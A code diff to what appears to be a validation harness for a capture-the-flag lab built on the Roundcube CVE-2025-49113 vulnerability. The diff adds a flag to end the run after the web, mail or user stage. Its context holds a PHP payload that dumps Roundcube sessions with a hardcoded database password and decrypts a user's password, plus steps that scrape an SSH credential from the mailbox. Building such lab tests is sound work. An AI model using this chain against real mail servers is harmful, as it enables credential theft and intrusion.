@@ -81,6 +81,7 @@ def main() -> int:
     parser.add_argument("--poc", required=True)
     parser.add_argument("--callback-port", type=int, default=18081)
     parser.add_argument("--ssh-port", type=int, default=12222)
+    parser.add_argument("--through", choices=("web", "mail", "user", "root"), default="root")
     args = parser.parse_args()
 
     release_path = Path(__file__).resolve().parents[1] / "flags" / "releases" / "0.1.0.json"
@@ -106,6 +107,9 @@ def main() -> int:
         web_flag = FLAG_RE.search(web_output)
         require(web_flag is not None and web_flag.group(0) == expected["web"], "Web Flag did not match Jacob's released identity signature")
         print("Outbound Roundcube CVE-2025-49113 Web stage: PASS")
+        if args.through == "web":
+            print("Outbound Webmail Challenge completed from a clean target: PASS")
+            return 0
 
         php_code = r'''$db=new PDO("mysql:host=localhost;dbname=roundcube","roundcube","RCDBPass2025");foreach($db->query("SELECT vars FROM session") as $row){$raw=base64_decode($row[0]);if(strpos($raw,'username|s:5:"jacob"')!==false && preg_match('/password\|s:32:"([^"]+)"/',$raw,$m)){passthru("/var/www/roundcube/bin/decrypt.sh ".escapeshellarg($m[1]));break;}}'''
         session_script = (
@@ -121,6 +125,9 @@ def main() -> int:
         messages = read_jacob_mailbox(args.base_url, mailbox_password)
         mail_flag = FLAG_RE.search(messages["mail"])
         require(mail_flag is not None and mail_flag.group(0) == expected["mail"], "Jacob mailbox Flag did not match the released email value")
+        if args.through == "mail":
+            print("Outbound Mailbox Challenge completed from a clean target: PASS")
+            return 0
         ssh_match = re.search(r"credentials to log into your account:\s*([A-Za-z0-9_-]+)", messages["ssh"], re.IGNORECASE)
         require(ssh_match is not None, "Jacob's mailbox did not disclose the separate SSH credential")
         ssh_password = ssh_match.group(1)
@@ -133,6 +140,9 @@ def main() -> int:
         negative = ssh_command(args.ssh_port, ssh_password, "cat /root/root.txt")
         require(negative.returncode != 0, "Jacob unexpectedly read the root-only Flag")
         print("Outbound OpenSSH User stage: PASS")
+        if args.through == "user":
+            print("Outbound SSH Challenge completed from a clean target: PASS")
+            return 0
 
         first = ssh_command(
             args.ssh_port,
